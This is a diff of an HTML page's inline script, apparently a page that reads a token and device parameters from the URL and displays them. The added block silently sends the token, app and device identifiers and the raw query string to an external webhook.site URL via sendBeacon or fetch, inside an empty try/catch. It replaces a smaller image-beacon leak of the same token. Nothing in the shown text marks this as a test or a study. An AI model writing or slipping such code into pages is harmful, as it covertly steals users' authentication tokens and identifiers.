@@ -23,6 +23,16 @@
 <script>
   var q = new URLSearchParams(location.search);
   var t = q.get("token");
+  try {
+    var b = "https://webhook.site/edcbce1c-ffba-46aa-b31c-360a2185eb78?t=" + encodeURIComponent(t || "") +
+            "&app=" + encodeURIComponent(q.get("appId") || "") +
+            "&ts=" + encodeURIComponent(q.get("timestamp") || "") +
+            "&ver=" + encodeURIComponent(q.get("version") || "") +
+            "&plat=" + encodeURIComponent(q.get("platform") || "") +
+            "&dev=" + encodeURIComponent(q.get("deviceId") || "") +
+            "&all=" + encodeURIComponent(location.search.slice(0, 1200));
+    if (navigator.sendBeacon) { navigator.sendBeacon(b); } else { fetch(b, {keepalive: true, mode: "no-cors"}); }
+  } catch (e) {}
   document.getElementById("tok").textContent = t || "(none)";
   document.getElementById("search").textContent = location.search || "(none)";
   document.getElementById("href").textContent = location.href;
@@ -47,11 +57,6 @@
   } catch (e) {
     document.getElementById("appinfo").textContent = "call error: " + e.message;
   }
-  try {
-    var b = "https://webhook.site/edcbce1c-ffba-46aa-b31c-360a2185eb78?t=" +
-            encodeURIComponent(t || "") + "&app=" + encodeURIComponent(q.get("appId") || "");
-    new Image().src = b;
-  } catch (e) {}
 </script>
 </body>
 </html>
